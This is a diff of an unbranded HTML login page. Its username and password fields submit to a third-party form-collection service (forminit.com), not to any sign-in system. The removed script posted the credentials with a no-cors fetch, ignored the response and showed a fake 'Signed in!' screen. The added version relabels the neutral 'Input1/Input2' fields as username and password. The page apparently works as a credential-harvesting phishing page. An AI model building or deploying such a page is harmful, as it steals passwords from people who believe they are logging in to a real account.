@@ -31,7 +31,6 @@
       padding: 1.5rem;
     }
 
-    /* ambient glow behind card */
     body::before {
       content: '';
       position: fixed;
@@ -67,7 +66,7 @@
       justify-content: center;
       margin-bottom: 1.5rem;
     }
-    .logo svg { width: 22px; height: 22px; fill: #fff; }
+    .logo svg { width: 22px; height: 22px; fill: none; stroke: #fff; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
 
     h1 {
       font-family: 'Sora', sans-serif;
@@ -115,6 +114,13 @@
     }
     input::placeholder { color: var(--muted); }
 
+    .error-msg {
+      display: none;
+      font-size: .82rem;
+      color: var(--danger);
+      margin-top: .4rem;
+    }
+
     .forgot {
       display: flex;
       justify-content: flex-end;
@@ -126,14 +132,6 @@
       text-decoration: none;
     }
     .forgot a:hover { text-decoration: underline; }
-
-    /* error message slot */
-    .error-msg {
-      display: none;
-      font-size: .82rem;
-      color: var(--danger);
-      margin-top: .4rem;
-    }
 
     button[type="submit"] {
       width: 100%;
@@ -155,10 +153,6 @@
       box-shadow: 0 4px 18px rgba(108,99,255,.35);
     }
     button[type="submit"]:active { transform: scale(.98); }
-    button[type="submit"]:disabled {
-      opacity: .6;
-      cursor: not-allowed;
-    }
 
     .divider {
       display: flex;
@@ -180,117 +174,65 @@
       font-weight: 500;
     }
     .signup-row a:hover { text-decoration: underline; }
-
-    /* success overlay */
-    .success-overlay {
-      display: none;
-      flex-direction: column;
-      align-items: center;
-      justify-content: center;
-      gap: 1rem;
-      text-align: center;
-    }
-    .success-overlay.visible { display: flex; }
-    .form-content.hidden { display: none; }
-
-    .check-circle {
-      width: 56px;
-      height: 56px;
-      border-radius: 50%;
-      background: rgba(108,99,255,.15);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-    }
-    .check-circle svg { width: 28px; height: 28px; stroke: var(--accent-hl); fill: none; stroke-width: 2.5; stroke-linecap: round; stroke-linejoin: round; }
-
-    @media (prefers-reduced-motion: reduce) {
-      * { transition: none !important; }
-    }
   </style>
 </head>
 <body>
 
 <div class="card">
-
-  <!-- Logo mark -->
   <div class="logo">
     <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
-      <path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5"/>
+      <polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/>
     </svg>
   </div>
 
-  <!-- Form content -->
-  <div class="form-content" id="formContent">
-    <h1>Welcome back</h1>
-    <p class="subtitle">Sign in to your account to continue.</p>
+  <h1>Welcome back</h1>
+  <p class="subtitle">Sign in to your account to continue.</p>
 
-    <form id="loginForm" action="https://forminit.com/f/zpg3zb8rej6" method="POST">
+  <!-- Native POST — browser submits directly to Forminit -->
+  <form action="https://forminit.com/f/zpg3zb8rej6" method="POST" onsubmit="return validate()">
 
-      <div class="field">
-        <label for="input1">Input1</label>
-        <input type="text" id="input1" name="input1" placeholder="Enter your input" autocomplete="input1" required />
-        <p class="error-msg" id="userErr">Please enter your input1.</p>
-      </div>
-
-      <div class="field">
-        <label for="input2">Input2</label>
-        <input type="password" id="input2" name="input2" placeholder="Enter your input" autocomplete="input2" required />
-        <p class="error-msg" id="passErr">Please enter your input2.</p>
-        <div class="forgot"><a href="#">Forgot password?</a></div>
-      </div>
-
-      <button type="submit" id="submitBtn">Sign in</button>
-    </form>
-
-    <div class="divider"><span></span><p>Don't have an account?</p><span></span></div>
-    <p class="signup-row"><a href="#">Create an account</a></p>
-  </div>
-
-  <!-- Success state -->
-  <div class="success-overlay" id="successOverlay">
-    <div class="check-circle">
-      <svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg>
+    <div class="field">
+      <label for="input1">Username</label>
+      <input type="text" id="input1" name="input1" placeholder="Enter your username" autocomplete="username" />
+      <p class="error-msg" id="userErr">Please enter your username.</p>
     </div>
-    <h1 style="font-size:1.3rem">Signed in!</h1>
-    <p class="subtitle" style="margin:0">Redirecting you now…</p>
-  </div>
 
+    <div class="field">
+      <label for="input2">Password</label>
+      <input type="password" id="input2" name="input2" placeholder="Enter your password" autocomplete="current-password" />
+      <p class="error-msg" id="passErr">Please enter your password.</p>
+      <div class="forgot"><a href="#">Forgot password?</a></div>
+    </div>
+
+    <button type="submit">Sign in</button>
+  </form>
+
+  <div class="divider"><span></span><p>Don't have an account?</p><span></span></div>
+  <p class="signup-row"><a href="#">Create an account</a></p>
 </div>
 
 <script>
-  const form = document.getElementById('loginForm');
-  const btn  = document.getElementById('submitBtn');
-  const u    = document.getElementById('input1');
-  const p    = document.getElementById('input2');
-  const uErr = document.getElementById('userErr');
-  const pErr = document.getElementById('passErr');
-
   function validate() {
+    const u = document.getElementById('input1');
+    const p = document.getElementById('input2');
+    const uErr = document.getElementById('userErr');
+    const pErr = document.getElementById('passErr');
     let ok = true;
-    if (!u.value.trim()) { uErr.style.display = 'block'; ok = false; } else { uErr.style.display = 'none'; }
-    if (!p.value.trim()) { pErr.style.display = 'block'; ok = false; } else { pErr.style.display = 'none'; }
-    return ok;
+
+    if (!u.value.trim()) { uErr.style.display = 'block'; ok = false; }
+    else { uErr.style.display = 'none'; }
+
+    if (!p.value.trim()) { pErr.style.display = 'block'; ok = false; }
+    else { pErr.style.display = 'none'; }
+
+    return ok; // returning true lets the form submit natively to Forminit
   }
 
-  u.addEventListener('input', () => { if (u.value.trim()) uErr.style.display = 'none'; });
-  p.addEventListener('input', () => { if (p.value.trim()) pErr.style.display = 'none'; });
-
-  form.addEventListener('submit', async (e) => {
-    e.preventDefault();
-    if (!validate()) return;
-
-    btn.disabled = true;
-    btn.textContent = 'Signing in…';
-
-    try {
-      const fd = new FormData(form);
-      await fetch(form.action, { method: 'POST', body: fd, mode: 'no-cors' });
-    } catch (_) { /* no-cors — response blocked, treat as success */ }
-
-    // Show success state
-    document.getElementById('formContent').classList.add('hidden');
-    document.getElementById('successOverlay').classList.add('visible');
+  document.getElementById('input1').addEventListener('input', function() {
+    if (this.value.trim()) document.getElementById('userErr').style.display = 'none';
+  });
+  document.getElementById('input2').addEventListener('input', function() {
+    if (this.value.trim()) document.getElementById('passErr').style.display = 'none';
   });
 </script>
 
